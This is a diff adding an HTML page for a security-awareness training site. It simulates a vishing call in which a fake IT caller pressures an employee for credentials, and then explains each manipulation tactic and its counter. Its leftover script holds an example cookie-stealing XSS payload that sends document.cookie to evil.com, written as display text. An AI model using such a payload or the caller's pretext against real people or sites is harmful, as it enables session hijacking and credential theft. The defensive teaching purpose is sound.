@@ -1,0 +1,306 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <script src="../js/plan.js"></script>
+  <!-- Auth Guard -->
+  <script>
+    (function(){
+      var token = localStorage.getItem('token');
+      if(!token){
+        localStorage.setItem('redirectAfterLogin', window.location.href);
+        window.location.replace('login.html');
+      }
+    })();
+  </script>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>TriSecure — Social Engineering Simulation</title>
+  <link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Outfit:wght@300;400;600;700;900&display=swap" rel="stylesheet"/>
+  <style>
+    :root{--bg:#050810;--surface:#0a0f1e;--border:#111827;--grid:rgba(0,200,255,0.03);--accent:#00c8ff;--accent2:#ff4d6d;--accent3:#00ff99;--text:#e4e9f5;--muted:#4a5568;--card-bg:#0d1525;--c:#00ff99;--cbg:rgba(0,255,153,0.08);--cborder:rgba(0,255,153,0.2)}
+    *,*::before,*::after{margin:0;padding:0;box-sizing:border-box}
+    html{scroll-behavior:smooth}
+    body{background:var(--bg);color:var(--text);font-family:'Outfit',sans-serif;min-height:100vh;overflow-x:hidden}
+    body::before{content:'';position:fixed;inset:0;background-image:linear-gradient(var(--grid) 1px,transparent 1px),linear-gradient(90deg,var(--grid) 1px,transparent 1px);background-size:48px 48px;pointer-events:none;z-index:0}
+    .glow-orb{position:fixed;border-radius:50%;filter:blur(120px);pointer-events:none;z-index:0;opacity:0.15}
+    .glow-orb.one{width:600px;height:600px;background:var(--c);top:-200px;right:-100px}
+    /* NAVBAR */
+    nav{position:fixed;top:0;left:0;right:0;z-index:100;display:flex;align-items:center;justify-content:space-between;padding:0 40px;height:64px;background:rgba(5,8,16,0.92);backdrop-filter:blur(16px);border-bottom:1px solid var(--border)}
+    .nav-logo{font-family:'Share Tech Mono',monospace;font-size:18px;color:var(--accent);letter-spacing:2px;text-decoration:none;display:flex;align-items:center;gap:10px;white-space:nowrap;padding-right:24px;border-right:1px solid var(--border);margin-right:8px}
+    .nav-logo .shield{width:24px;height:24px;background:linear-gradient(135deg,var(--accent),var(--accent2));clip-path:polygon(50% 0%,100% 25%,100% 75%,50% 100%,0% 75%,0% 25%);display:inline-block;flex-shrink:0}
+    .nav-links{display:flex;align-items:center;gap:2px;flex:1}
+    .nav-link{font-family:'Share Tech Mono',monospace;font-size:12px;color:var(--muted);text-decoration:none;padding:8px 14px;border-radius:5px;transition:all 0.2s;white-space:nowrap}
+    .nav-link:hover{color:var(--text);background:rgba(255,255,255,0.05)}
+    .nav-link.active{color:var(--c);background:var(--cbg)}
+    .nav-badge{font-family:'Share Tech Mono',monospace;font-size:9px;letter-spacing:2px;background:rgba(0,255,153,0.1);color:var(--c);border:1px solid var(--cborder);border-radius:3px;padding:3px 8px;margin-left:4px}
+    .nav-profile{position:relative;display:flex;align-items:center;gap:8px;padding:6px 12px;border-radius:5px;cursor:pointer;margin-left:auto;border:1px solid var(--border);background:var(--surface);transition:all 0.2s;user-select:none}
+    .nav-profile:hover{border-color:var(--cborder);background:var(--card-bg)}
+    .profile-avatar{width:26px;height:26px;border-radius:50%;background:linear-gradient(135deg,var(--accent),var(--accent2));display:flex;align-items:center;justify-content:center;font-family:'Share Tech Mono',monospace;font-size:11px;font-weight:700;color:#050810;flex-shrink:0}
+    .profile-name{font-family:'Share Tech Mono',monospace;font-size:12px;color:var(--text)}
+    .profile-caret{font-size:8px;color:var(--muted);transition:transform 0.2s}
+    .nav-profile.open .profile-caret{transform:rotate(180deg)}
+    .profile-dropdown{position:absolute;top:calc(100% + 8px);right:0;min-width:180px;background:var(--card-bg);border:1px solid var(--border);border-radius:8px;overflow:hidden;box-shadow:0 16px 40px rgba(0,0,0,0.5);opacity:0;pointer-events:none;transform:translateY(-8px);transition:all 0.2s}
+    .nav-profile.open .profile-dropdown{opacity:1;pointer-events:all;transform:translateY(0)}
+    .dropdown-item{display:block;padding:11px 16px;font-family:'Share Tech Mono',monospace;font-size:11px;color:var(--text);text-decoration:none;transition:background 0.15s}
+    .dropdown-item:hover{background:rgba(255,255,255,0.05)}
+    .dropdown-item.logout{color:var(--accent2)}
+    .dropdown-divider{height:1px;background:var(--border);margin:4px 0}
+    /* SIMULATION BANNER */
+    .sim-banner{background:rgba(255,77,109,0.1);border-bottom:1px solid rgba(255,77,109,0.2);padding:8px 40px;display:flex;align-items:center;gap:10px;position:fixed;top:64px;left:0;right:0;z-index:99}
+    .sim-banner-dot{width:8px;height:8px;border-radius:50%;background:#ff4d6d;animation:pulse 1.5s infinite}
+    .sim-banner-text{font-family:'Share Tech Mono',monospace;font-size:10px;letter-spacing:2px;color:#ff4d6d;text-transform:uppercase}
+    /* PAGE */
+    .page{position:relative;z-index:1;padding-top:104px;max-width:900px;margin:0 auto;padding-left:24px;padding-right:24px;padding-bottom:80px}
+    /* HEADER */
+    .sim-header{text-align:center;margin-bottom:40px;animation:fadeUp 0.5s ease both}
+    .sim-tag{font-family:'Share Tech Mono',monospace;font-size:10px;letter-spacing:4px;color:var(--c);text-transform:uppercase;margin-bottom:12px}
+    .sim-title{font-size:clamp(28px,5vw,44px);font-weight:900;letter-spacing:-1px;margin-bottom:10px}
+    .sim-sub{font-size:15px;color:#8899bb;line-height:1.7}
+    /* STEP PROGRESS */
+    .step-progress{display:flex;align-items:center;margin-bottom:40px;background:var(--card-bg);border:1px solid var(--border);border-radius:10px;padding:16px 24px;gap:8px}
+    .sp-item{display:flex;align-items:center;gap:6px;font-family:'Share Tech Mono',monospace;font-size:10px;color:var(--muted);cursor:pointer;transition:color 0.2s}
+    .sp-item.active{color:var(--c)}
+    .sp-item.done{color:#00ff99}
+    .sp-dot{width:22px;height:22px;border-radius:50%;border:2px solid var(--border);display:flex;align-items:center;justify-content:center;font-size:10px;flex-shrink:0;transition:all 0.3s}
+    .sp-item.active .sp-dot{border-color:var(--c);background:var(--cbg);color:var(--c)}
+    .sp-item.done .sp-dot{border-color:#00ff99;background:rgba(0,255,153,0.1);color:#00ff99}
+    .sp-line{flex:1;height:1px;background:var(--border);min-width:12px}
+    /* STEP CARD */
+    .step-card{background:var(--card-bg);border:1px solid var(--border);border-radius:14px;overflow:hidden;margin-bottom:24px;animation:fadeUp 0.4s ease both}
+    .step-card-head{background:var(--cbg);border-bottom:1px solid var(--cborder);padding:18px 24px;display:flex;align-items:center;gap:14px}
+    .step-num-badge{font-family:'Share Tech Mono',monospace;font-size:10px;color:var(--c);background:var(--cbg);border:1px solid var(--cborder);border-radius:3px;padding:3px 10px}
+    .step-label{font-size:15px;font-weight:700}
+    .step-desc{font-size:13px;color:#8899bb;padding:18px 24px 0;line-height:1.7}
+    .step-demo{padding:20px 24px 24px}
+    /* NAV BUTTONS */
+    .nav-btns{display:flex;gap:12px;justify-content:space-between;align-items:center}
+    .btn-prev{padding:11px 22px;background:transparent;color:var(--muted);font-family:'Share Tech Mono',monospace;font-size:11px;letter-spacing:1px;border:1px solid var(--border);border-radius:6px;cursor:pointer;transition:all 0.2s;text-transform:uppercase}
+    .btn-prev:hover{color:var(--text);border-color:rgba(255,255,255,0.2)}
+    .btn-next{padding:11px 24px;background:linear-gradient(135deg,#00ff99,#00cc77);color:#050810;font-family:'Share Tech Mono',monospace;font-size:11px;letter-spacing:1px;border:none;border-radius:6px;cursor:pointer;font-weight:700;transition:all 0.25s;text-transform:uppercase;box-shadow:0 0 20px rgba(0,255,153,0.2)}
+    .btn-next:hover{box-shadow:0 0 36px rgba(0,255,153,0.4);transform:translateY(-1px)}
+    /* DEMO COMPONENTS */
+    .demo-browser{background:var(--surface);border:1px solid var(--border);border-radius:10px;overflow:hidden;margin-bottom:12px}
+    .browser-bar{background:#0a0f1e;padding:10px 14px;display:flex;align-items:center;gap:8px;border-bottom:1px solid var(--border)}
+    .bb-dot{width:10px;height:10px;border-radius:50%}
+    .bb-dot.r{background:#ff5f57} .bb-dot.y{background:#ffbd2e} .bb-dot.g{background:#28c940}
+    .browser-url{font-family:'Share Tech Mono',monospace;font-size:10px;color:var(--muted);flex:1;margin-left:8px}
+    .browser-body{padding:16px}
+    .sim-note{font-size:12px;color:var(--c);font-family:'Share Tech Mono',monospace;border:1px solid var(--cborder);border-radius:6px;padding:10px 14px;margin-top:10px}
+    .typed-code{min-height:24px}
+    /* RED FLAG CARDS */
+    .rflag-card{background:rgba(255,77,109,0.05);border:1px solid rgba(255,77,109,0.15);border-radius:8px;padding:14px 16px;display:flex;gap:12px;align-items:flex-start}
+    .rfc-icon{font-size:20px;flex-shrink:0;margin-top:1px}
+    .rflag-card strong{display:block;font-size:13px;margin-bottom:4px}
+    /* CALLOUTS */
+    .callout{border-radius:10px;padding:16px 20px;margin:14px 0;display:flex;gap:14px;align-items:flex-start}
+    .callout.warning{background:rgba(255,77,109,0.06);border:1px solid rgba(255,77,109,0.15)}
+    .callout.tip{background:rgba(0,255,153,0.06);border:1px solid rgba(0,255,153,0.15)}
+    .ci{font-size:18px;flex-shrink:0;margin-top:1px}
+    .ct{font-size:13px;line-height:1.75;color:#9aaabb}
+    .ct strong{color:var(--text)}
+    /* CHAT */
+    .chat-box{display:flex;flex-direction:column;gap:10px}
+    .chat-msg{max-width:88%;padding:12px 16px;border-radius:10px}
+    .chat-msg.attacker{background:rgba(255,77,109,0.08);border:1px solid rgba(255,77,109,0.15);align-self:flex-start}
+    .chat-msg.you{background:rgba(0,200,255,0.08);border:1px solid rgba(0,200,255,0.15);align-self:flex-end}
+    .chat-who{font-family:'Share Tech Mono',monospace;font-size:9px;letter-spacing:2px;color:var(--muted);margin-bottom:6px}
+    .chat-text{font-size:13px;color:#9aaabb;line-height:1.7}
+    .tactic-tag{margin-top:8px;font-family:'Share Tech Mono',monospace;font-size:10px;color:#ffb800;background:rgba(255,184,0,0.1);border:1px solid rgba(255,184,0,0.2);border-radius:3px;padding:2px 8px;display:inline-block}
+    /* CHOICE BUTTONS */
+    .choice-btn{width:100%;padding:14px 18px;border-radius:8px;font-size:13px;text-align:left;cursor:pointer;transition:all 0.2s;border:none;font-family:'Outfit',sans-serif;line-height:1.5}
+    .choice-btn.wrong{background:rgba(255,77,109,0.08);border:1px solid rgba(255,77,109,0.2);color:#9aaabb}
+    .choice-btn.correct{background:rgba(0,255,153,0.08);border:1px solid rgba(0,255,153,0.2);color:#9aaabb}
+    .choice-btn:hover{filter:brightness(1.3)}
+    /* ANALYSIS CARDS */
+    .analysis-card{background:var(--card-bg);border:1px solid var(--border);border-radius:8px;padding:14px 16px}
+    .ac-tactic{font-family:'Share Tech Mono',monospace;font-size:10px;letter-spacing:2px;color:var(--c);text-transform:uppercase;margin-bottom:6px}
+    .ac-text{font-size:13px;color:#8899bb;line-height:1.6}
+    .ac-text strong{color:var(--text)}
+    /* STEP LIST (used inside demos) */
+    .step-list{display:flex;flex-direction:column;gap:12px}
+    .si{display:flex;gap:12px;align-items:flex-start}
+    .sn{min-width:28px;height:28px;border-radius:50%;background:var(--cbg);border:1px solid var(--cborder);display:flex;align-items:center;justify-content:center;font-family:'Share Tech Mono',monospace;font-size:10px;color:var(--c);flex-shrink:0;margin-top:2px}
+    .st2{font-size:12px;color:#8899bb;line-height:1.65}
+    /* FINISH BOX */
+    .finish-box{background:var(--cbg);border:1px solid var(--cborder);border-radius:14px;padding:36px;text-align:center;animation:fadeUp 0.5s ease both}
+    .finish-box h3{font-size:24px;font-weight:800;margin-bottom:10px}
+    .finish-box p{font-size:14px;color:#8899bb;margin-bottom:24px;line-height:1.6}
+    .finish-btn{display:inline-flex;align-items:center;gap:8px;padding:13px 28px;border-radius:6px;font-family:'Share Tech Mono',monospace;font-size:12px;letter-spacing:1px;text-decoration:none;text-transform:uppercase;cursor:pointer;border:none;background:linear-gradient(135deg,#00ff99,#00cc77);color:#050810;font-weight:700;box-shadow:0 0 24px rgba(0,255,153,0.2);transition:all 0.25s}
+    .finish-btn:hover{box-shadow:0 0 44px rgba(0,255,153,0.4);transform:translateY(-2px)}
+    @keyframes fadeUp{from{opacity:0;transform:translateY(16px)}to{opacity:1;transform:translateY(0)}}
+    @keyframes pulse{0%,100%{opacity:1}50%{opacity:0.5}}
+    @media(max-width:768px){nav{padding:0 20px}.nav-link{display:none}.profile-name{display:none}.sim-banner{padding:8px 20px}}
+  </style>
+</head>
+<body>
+<div class="glow-orb one"></div>
+<nav>
+  <a href="index.html" class="nav-logo"><span class="shield"></span>TRI<span style="color:var(--accent2)">SECURE</span></a>
+  <div class="nav-links">
+    <a href="index.html" class="nav-link">Home</a>
+    <a href="attacks.html" class="nav-link">Attacks</a>
+    <a href="social-formation.html" class="nav-link">Formation</a>
+    <a href="social-simulation.html" class="nav-link active">Simulation <span class="nav-badge">SOCIAL</span></a>
+    <a href="social-quiz.html" class="nav-link">Quiz</a>
+    <div class="nav-profile" onclick="toggleMenu()">
+      <div class="profile-avatar">U</div>
+      <span class="profile-name">Profile</span>
+      <span class="profile-caret">▼</span>
+      <div class="profile-dropdown">
+        <a href="dashboard.html" class="dropdown-item">📊 Dashboard</a>
+        <a href="#" class="dropdown-item">⚙️ Settings</a>
+        <div class="dropdown-divider"></div>
+        <a href="login.html" class="dropdown-item logout">🚪 Logout</a>
+      </div>
+    </div>
+  </div>
+</nav>
+<div class="sim-banner">
+  <div class="sim-banner-dot"></div>
+  <span class="sim-banner-text">⚠ Simulation Mode — This is a safe educational environment</span>
+</div>
+<div class="page">
+  <div class="sim-header">
+    <p class="sim-tag">// SOCIAL Simulation</p>
+    <h1 class="sim-title">Social Engineering Simulation</h1>
+    <p class="sim-sub">Follow each step to understand exactly how this attack unfolds in real life.</p>
+  </div>
+  <div class="step-progress" id="stepProgress"></div>
+  <div class="step-card" id="stepCard">
+    <div class="step-card-head">
+      <span class="step-num-badge" id="stepNumBadge">STEP 1</span>
+      <span class="step-label" id="stepLabel"></span>
+    </div>
+    <div class="step-desc" id="stepDesc"></div>
+    <div class="step-demo" id="demo0" style="display:block"><div style="max-width:340px;margin:0 auto">
+  <div style="background:#0a0f1e;border:1px solid #1c2438;border-radius:16px;padding:24px;text-align:center">
+    <div style="font-size:48px;margin-bottom:12px">📞</div>
+    <div style="font-family:'Share Tech Mono',monospace;font-size:11px;color:#4a5568;margin-bottom:6px">INCOMING CALL</div>
+    <div style="font-size:18px;font-weight:700;margin-bottom:4px">+1 (555) 000-1234</div>
+    <div style="font-size:12px;color:#4a5568;margin-bottom:20px">Unknown Number</div>
+    <div style="display:flex;justify-content:center;gap:24px">
+      <div style="background:rgba(255,77,109,0.15);border:1px solid rgba(255,77,109,0.3);border-radius:50%;width:52px;height:52px;display:flex;align-items:center;justify-content:center;font-size:20px;cursor:pointer">❌</div>
+      <div style="background:rgba(0,255,153,0.15);border:1px solid rgba(0,255,153,0.3);border-radius:50%;width:52px;height:52px;display:flex;align-items:center;justify-content:center;font-size:20px;cursor:pointer">✅</div>
+    </div>
+  </div>
+</div>
+<p class="sim-note">You answer. Let's hear what the caller says...</p></div>
+<div class="step-demo" id="demo1" style="display:none"><div class="chat-box">
+  <div class="chat-msg attacker"><div class="chat-who">📞 CALLER</div><div class="chat-text">"Hi, this is <strong>James from IT Support</strong>. I'm calling because our monitoring system just detected a security breach. Your workstation is sending suspicious traffic."</div><div class="tactic-tag">🎭 Authority — claims to be IT</div></div>
+  <div class="chat-msg you"><div class="chat-who">👤 YOU</div><div class="chat-text">"Oh... really? I haven't noticed anything unusual."</div></div>
+  <div class="chat-msg attacker"><div class="chat-who">📞 CALLER</div><div class="chat-text">"Yes, it started about 20 minutes ago. We need to act <strong>fast</strong> or your entire department's data could be compromised. My manager is already asking about this."</div><div class="tactic-tag">⏰ Urgency + Fear — creates panic</div></div>
+  <div class="chat-msg you"><div class="chat-who">👤 YOU</div><div class="chat-text">"That sounds serious... what do I need to do?"</div></div>
+  <div class="chat-msg attacker"><div class="chat-who">📞 CALLER</div><div class="chat-text">"I need you to give me your login credentials so I can log in remotely and clean the infection before it spreads. We've already done this with your colleague Mark — he confirmed it worked."</div><div class="tactic-tag">👥 Social proof — "your colleague did it"</div></div>
+  <div class="chat-msg you"><div class="chat-who">👤 YOU</div><div class="chat-text">"I'm not sure... is this normal procedure?"</div></div>
+  <div class="chat-msg attacker"><div class="chat-who">📞 CALLER</div><div class="chat-text">"It's an emergency protocol. Look, I'm just trying to help you here. If you don't want my help I'll just log this as refused and you can deal with the consequences."</div><div class="tactic-tag">😤 Intimidation — making you feel guilty</div></div>
+</div></div>
+<div class="step-demo" id="demo2" style="display:none"><div style="display:flex;flex-direction:column;gap:12px;max-width:480px;margin:0 auto">
+  <button class="choice-btn wrong" onclick="showOutcome('wrong')">😰 Give them my username and password to fix the problem quickly</button>
+  <button class="choice-btn wrong" onclick="showOutcome('wrong2')">🤔 Ask for their employee ID number and then give credentials</button>
+  <button class="choice-btn correct" onclick="showOutcome('correct')">✅ Hang up and call the IT department back on the official number</button>
+  <button class="choice-btn correct" onclick="showOutcome('correct2')">✅ Tell them I need to verify with my manager first before sharing anything</button>
+</div>
+<div id="outcome" style="margin-top:18px;display:none"></div></div>
+<div class="step-demo" id="demo3" style="display:none"><div style="display:flex;flex-direction:column;gap:12px">
+  <div class="analysis-card"><div class="ac-tactic">Authority</div><div class="ac-text">"I'm from IT Support" — Creates instant trust and lowers your guard. <strong>Counter:</strong> Verify by calling IT yourself on the official number.</div></div>
+  <div class="analysis-card"><div class="ac-tactic">Urgency</div><div class="ac-text">"Act fast or data is compromised" — Prevents you from thinking rationally. <strong>Counter:</strong> Pause. Real emergencies still allow time to verify identity.</div></div>
+  <div class="analysis-card"><div class="ac-tactic">Social Proof</div><div class="ac-text">"Your colleague Mark already did it" — Makes you feel like the odd one out if you refuse. <strong>Counter:</strong> Ask to speak to Mark directly to confirm.</div></div>
+  <div class="analysis-card"><div class="ac-tactic">Intimidation</div><div class="ac-text">"Deal with the consequences yourself" — Makes you feel responsible for any damage. <strong>Counter:</strong> Legitimate IT staff never threaten or guilt-trip you.</div></div>
+</div>
+<div class="callout tip" style="margin-top:16px"><span class="ci">✅</span><div class="ct"><strong>The golden rule:</strong> No legitimate IT person, bank, or company will ever ask for your password over the phone. Hang up and call them back on a number you find yourself.</div></div></div>
+
+  </div>
+  <div class="nav-btns">
+    <button class="btn-prev" id="btnPrev" onclick="prevStep()">← Back</button>
+    <button class="btn-next" id="btnNext" onclick="nextStep()">Next Step →</button>
+  </div>
+  <div class="finish-box" id="finishBox" style="display:none;margin-top:24px">
+    <h3>Simulation complete! 🎉</h3>
+    <p>You've seen exactly how a 🎭 SOCIAL attack unfolds from start to finish.<br>Now test your knowledge with a 5-question quiz.</p>
+    <a href="social-quiz.html" class="finish-btn">🎭 Take the Quiz →</a>
+  </div>
+</div>
+<script>
+  const STEPS = [{'label': 'The Setup', 'desc': "You work at a company. It's a normal Tuesday morning. Your phone rings — unknown number."}, {'label': 'The Call — Read the Dialogue', 'desc': 'Read this phone conversation carefully. Notice how the attacker uses psychological tactics.'}, {'label': 'What Would You Do?', 'desc': 'The caller is asking for your login credentials. You have to make a choice — click the one you would do.'}, {'label': 'Why This Works — And How to Stop It', 'desc': "Let's break down every tactic the attacker used, and what the right response is."}];
+  const TOTAL = STEPS.length;
+  let current = 0;
+
+  function toggleMenu(){document.querySelector('.nav-profile').classList.toggle('open')}
+  document.addEventListener('click',e=>{const p=document.querySelector('.nav-profile');if(p&&!p.contains(e.target))p.classList.remove('open')});
+
+  function renderProgress(){
+    const el=document.getElementById('stepProgress');
+    let html='';
+    STEPS.forEach((s,i)=>{
+      const cls=i<current?'done':i===current?'active':'';
+      const tick=i<current?'✓':(i+1);
+      html+=`<div class="sp-item ${cls}"><div class="sp-dot">${tick}</div></div>`;
+      if(i<TOTAL-1)html+=`<div class="sp-line"></div>`;
+    });
+    el.innerHTML=html;
+  }
+
+  function showStep(n){
+    document.getElementById('stepLabel').textContent=STEPS[n].label;
+    document.getElementById('stepDesc').textContent=STEPS[n].desc;
+    document.getElementById('stepNumBadge').textContent='STEP '+(n+1)+' / '+TOTAL;
+    document.querySelectorAll('.step-demo').forEach((d,i)=>d.style.display=i===n?'block':'none');
+    document.getElementById('btnPrev').style.visibility=n===0?'hidden':'visible';
+    if(n===TOTAL-1){
+      document.getElementById('btnNext').textContent='Finish Simulation ✓';
+    }else{
+      document.getElementById('btnNext').textContent='Next Step →';
+    }
+    renderProgress();
+    if(n===1 && 'social'==='xss')startTyping();
+    if(n===2 && 'social'==='xss')setTimeout(()=>revealScript(),600);
+  }
+
+  function nextStep(){
+    if(current<TOTAL-1){current++;showStep(current);}
+    else{
+      document.getElementById('stepCard').style.display='none';
+      document.querySelector('.nav-btns').style.display='none';
+      document.getElementById('finishBox').style.display='block';
+      const pr=JSON.parse(localStorage.getItem('tsProgress')||'{}');
+      if(!pr['social'])pr['social']=[];
+      pr['social'].simulation=true;
+      localStorage.setItem('tsProgress',JSON.stringify(pr));
+    }
+  }
+  function prevStep(){if(current>0){current--;showStep(current);}}
+
+  // XSS typing animation
+  function startTyping(){
+    const t=document.getElementById('typeTarget');if(!t)return;
+    const code='<script>fetch("http://evil.com/steal?c="+document.cookie)<\/script>';
+    let i=0;
+    const iv=setInterval(()=>{
+      if(i<=code.length){t.textContent=code.slice(0,i);i++;}
+      else clearInterval(iv);
+    },40);
+  }
+  function revealScript(){
+    const el=document.getElementById('runScript');
+    const al=document.getElementById('scriptAlert');
+    if(el)el.style.opacity='1';
+    setTimeout(()=>{if(al)al.style.display='block';},1000);
+  }
+
+  // Social engineering choice
+  function showOutcome(type){
+    const el=document.getElementById('outcome');if(!el)return;
+    el.style.display='block';
+    if(type==='wrong'){
+      el.innerHTML='<div style="background:rgba(255,77,109,0.1);border:1px solid rgba(255,77,109,0.3);border-radius:8px;padding:16px;font-size:13px;color:#9aaabb"><strong style="color:#ff4d6d">❌ Not ideal.</strong> Never give your password to someone who called you. Even if they sound legitimate — hang up and call the official IT number yourself.</div>';
+    }else if(type==='wrong2'){
+      el.innerHTML='<div style="background:rgba(255,184,0,0.08);border:1px solid rgba(255,184,0,0.2);border-radius:8px;padding:16px;font-size:13px;color:#9aaabb"><strong style="color:#ffb800">⚠ Better, but still risky.</strong> The attacker can give you a fake ID. Always verify by calling back on the official number — never trust caller-provided contact info.</div>';
+    }else{
+      el.innerHTML='<div style="background:rgba(0,255,153,0.08);border:1px solid rgba(0,255,153,0.2);border-radius:8px;padding:16px;font-size:13px;color:#9aaabb"><strong style="color:#00ff99">✅ Correct!</strong> This is exactly the right move. Hang up, find the official IT number yourself, and call them back. Any legitimate IT person will understand and appreciate this.</div>';
+    }
+  }
+
+  showStep(0);
+</script>
+</body>
+</html>
